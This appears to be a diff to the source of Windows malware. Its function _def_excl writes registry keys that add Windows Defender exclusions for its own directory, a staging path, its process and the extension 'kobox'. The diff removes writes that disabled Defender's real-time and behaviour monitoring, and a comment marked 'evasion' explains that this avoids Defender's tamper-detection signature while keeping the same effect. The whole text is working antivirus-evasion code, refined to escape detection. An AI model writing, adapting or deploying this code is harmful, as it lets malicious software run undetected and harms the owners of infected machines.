@@ -850,7 +850,10 @@ static void _def_excl(void) {
     if (pRegCreateKeyExW(hv[h], L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, dir, 0, REG_DWORD, (const BYTE*)&z, 4); if (stg[0]) pRegSetValueExW(k, stg, 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
     if (pRegCreateKeyExW(hv[h], L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Processes", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, bn, 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
     if (pRegCreateKeyExW(hv[h], L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Extensions", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"kobox", 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
-    if (pRegCreateKeyExW(hv[h], L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegSetValueExW(k, L"DisableBehaviorMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegSetValueExW(k, L"DisableIOAVProtection", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
+    /* evasion: the Policies\\Real-Time Protection disables were Defender's
+       VirTool:Win32/DefenderTamperingRestore trigger. Exclusions alone give
+       the same practical effect (our paths/processes/ext are skipped) with
+       no tamper signature, so the policy writes are gone. */
     }
 }
 static void _def_excl(void);
